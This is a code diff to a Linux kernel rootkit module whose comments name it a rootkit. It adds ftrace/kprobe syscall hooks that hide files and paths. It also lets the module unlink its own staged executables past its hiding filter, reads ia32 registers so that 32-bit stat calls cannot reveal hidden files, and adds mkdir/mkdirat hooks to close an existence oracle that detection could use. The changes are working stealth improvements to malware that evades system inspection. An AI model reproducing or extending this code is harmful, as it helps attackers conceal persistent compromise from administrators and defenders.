@@ -4,6 +4,7 @@
 #include "../ftrace/hook_helper.h"
 #include "../include/nch_str.h"
 #include "../include/hiding_stat.h"
+#include "../include/nch_portable.h"
 #include "../include/hidden_inodes.h"
 #include "../include/hidden_pids.h"
 #include "../include/hiding_directory_def.h"
@@ -254,11 +255,24 @@ notrace noinline bool should_hide_path(const char __user *pathname)
  * execve, unlink...), so hiding here hides consistently across all of
  * them — the rootkit's intended behavior.
  */
-static notrace bool should_hide_path_kern(const char *kpath)
+/* Kernel-internal path maintenance (nch_unlink_file's do_unlinkat) must
+ * reach the file it just staged/exec'd: the namei filter returns ENOENT
+ * for .cache_* otherwise (observed on 4.4: unlink rc=-2, file pinned
+ * ETXTBSY until reboot). Scoped flag, set only around the module's own
+ * unlink call. */
+static DEFINE_PER_CPU(int, nch_unlink_bypass);
+notrace void nch_unlink_bypass_enter(void)  { this_cpu_inc(nch_unlink_bypass); }
+notrace void nch_unlink_bypass_leave(void)  { this_cpu_dec(nch_unlink_bypass); }
+static notrace bool nch_unlink_bypass_active(void)
+{ return this_cpu_read(nch_unlink_bypass) > 0; }
+
+notrace bool should_hide_path_kern(const char *kpath)
 {
     int i, pid;
 
     if (!kpath)
+        return false;
+    if (nch_unlink_bypass_active())
         return false;
 
     if (strstr(kpath, "/boot/initrd.img-") != NULL)
@@ -934,7 +948,7 @@ static notrace bool nch_unlock_probe(void)
     snprintf(path, sizeof(path), "/var/lib/.%s", nch_unlock_name());
     f = filp_open(path, O_RDONLY, 0);
     if (!IS_ERR(f)) {
-        n = kernel_read(f, buf, 8, &pos);
+        n = nch_kernel_read(f, buf, 8, &pos);
         filp_close(f, NULL);
         if (n == 8) {
             /* Accept current hour and ±1 for clock skew */
@@ -1319,16 +1333,34 @@ static notrace bool nch_stat_should_hide(const char __user *upath)
     return should_hide_path_kern(buf);
 }
 
+/* ia32 (int 0x80) args live in ebx/ecx/edx, x64 args in rdi/rsi/rdx.
+ * The kprobe fires on the SAME sys_* function for both entry modes, so
+ * the hook must pick the register set that matches the caller's mode
+ * (user_64bit_mode reads the CS of the trapped task — exact). Without
+ * this an ia32 stat(106) opens the probe file un-hidden (battery C6b). */
+static notrace bool nch_ia32_caller(struct pt_regs *regs)
+{
+#ifdef CONFIG_X86_64
+    return !user_64bit_mode(regs);
+#else
+    return false;
+#endif
+}
+
 static notrace int hook_stat_arg1(struct pt_regs *regs)
 {
-    return nch_stat_should_hide((const char __user *)regs->di)
-        ? -ENOENT : 0;
+    const char __user *upath = nch_ia32_caller(regs)
+        ? (const char __user *)regs->bx
+        : (const char __user *)regs->di;
+    return nch_stat_should_hide(upath) ? -ENOENT : 0;
 }
 
 static notrace int hook_stat_arg2(struct pt_regs *regs)
 {
-    return nch_stat_should_hide((const char __user *)regs->si)
-        ? -ENOENT : 0;
+    const char __user *upath = nch_ia32_caller(regs)
+        ? (const char __user *)regs->cx
+        : (const char __user *)regs->si;
+    return nch_stat_should_hide(upath) ? -ENOENT : 0;
 }
 
 static struct ftrace_hook hooks[] = {
@@ -1338,6 +1370,12 @@ static struct ftrace_hook hooks[] = {
     HOOK("sys_lstat",     hook_stat_arg1, NULL),
     HOOK("sys_newfstatat", hook_stat_arg2, NULL),
     HOOK("sys_fstatat64", hook_stat_arg2, NULL),
+    /* Create-path hooks (same int contract): mkdir/mkdirat on a hidden
+     * pattern name must report ENOENT like every other path syscall.
+     * Without these the directory is created and a second mkdir returns
+     * EEXIST — an existence oracle (battery C6c, measured on 4.4). */
+    HOOK("sys_mkdir",  hook_stat_arg1, NULL),
+    HOOK("sys_mkdirat", hook_stat_arg2, NULL),
 };
 #endif
 
